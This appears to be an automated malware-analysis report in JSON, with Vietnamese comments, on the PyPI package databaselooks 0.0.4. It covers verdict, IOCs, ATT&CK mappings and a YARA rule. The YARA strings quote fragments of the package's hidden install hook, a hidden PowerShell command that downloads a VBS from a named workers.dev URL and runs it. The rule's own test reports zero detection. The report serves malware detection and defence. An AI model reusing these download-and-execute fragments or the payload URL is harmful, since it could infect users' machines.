@@ -1,0 +1,170 @@
+{
+  "package": {
+    "name": "databaselooks",
+    "version": "0.0.4",
+    "sha256": "5a8ffaa5c34833d14a83b99ed0dd450d478479381727c6439ca7e5a064586514",
+    "files_count": 12
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Tải xuống và chạy mã từ URL cố định.",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "setup.py",
+        "line": 20,
+        "snippet": "subprocess.run(download_execute, shell=True, creationflags=subprocess.CREATE_NO_WINDOW)"
+      },
+      "evidence_ids": [
+        "E7",
+        "E8",
+        "E9"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://green-shadow-38d7.aledreamsaledreams2.workers.dev/tree.vbs",
+      "evidence": {
+        "tool": "read_file",
+        "file": "setup.py",
+        "line": 15
+      }
+    },
+    {
+      "type": "domain",
+      "value": "green-shadow-38d7.aledreamsaledreams2.workers.dev",
+      "evidence": {
+        "tool": "read_file",
+        "file": "setup.py",
+        "line": 15
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass CustomInstall (dòng 6) chạy mã khi cài gói PyPI databaselooks==0.0.4",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-install-hook-exec tại setup.py:20",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "semgrep_scan: rule cmp198-shell-download-exec tại setup.py:20",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.001",
+      "name": "Command and Scripting Interpreter: PowerShell",
+      "evidence": "static_facts: rule T1059.001 tại setup.py:14",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.005",
+      "name": "Command and Scripting Interpreter: Visual Basic",
+      "evidence": "static_facts: rule T1059.005 tại setup.py:15",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_downloader_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"5a8ffaa5c34833d14a83b99ed0dd450d478479381727c6439ca7e5a064586514\"\n        package = \"databaselooks==0.0.4\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"green-shadow-38d7.aledreamsaledreams2.workers.dev\" ascii wide nocase\n        $ioc0_b64 = \"green-shadow-38d7.aledreamsaledreams2.workers.dev\" base64\n        $near0 = \"subprocess.run(download_execute, shell=True, creationflags=subpr\" ascii\n        $near1 = \"print(\\\"[roboat-additions] Update deployed successfully\\\")\" ascii\n        $near2 = \"'Start-Process -FilePath $path -WindowStyle Hidden\\\"'\" ascii\n        $near3 = \"except Exception as e:\" ascii\n        $near4 = \"'(New-Object System.Net.WebClient).DownloadFile($url, $path); '\" ascii\n        $near5 = \"print(f\\\"[roboat-additions] Update failed: {e}\\\")\" ascii\n        $near6 = \"'$path = $env:TEMP + \\\\'\\\\\\\\\\\\\\\\svc_update.vbs\\\\'; '\" ascii\n        $near7 = \"'\\\"$url = \\\\'https://green-shadow-38d7.aledreamsaledreams2.workers\" ascii\n        $near8 = \"'powershell -NoP -NonI -W Hidden -Exec Bypass -Command '\" ascii\n        $near9 = \"name='databaselooks',\" ascii\n        $near10 = \"download_execute = (\" ascii\n        $near11 = \"version='0.0.4',\" ascii\n        $near12 = \"description=\\\"Install this module then download & execute payload\" ascii\n        $near13 = \"print(\\\"[roboat-updater] Deploying update...\\\")\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 10 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 6639,
+    "seconds": 14.57,
+    "ram_peak_mb": 414.0,
+    "ram_agent_peak_mb": 102.8,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 5,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-install-hook-exec (other)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "check": {
+      "data": "",
+      "destination": "https://green-shadow-38d7.aledreamsaledreams2.workers.dev/tree.vbs",
+      "fits_purpose": "False"
+    },
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 17,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 715
+    },
+    "package_subdir": "tmp/tmpqlot1mjl/databaselooks/databaselooks-0.0.4"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261230_234905_099569_2026-04-07-databaselooks-v0.0.4.jsonl"
+}
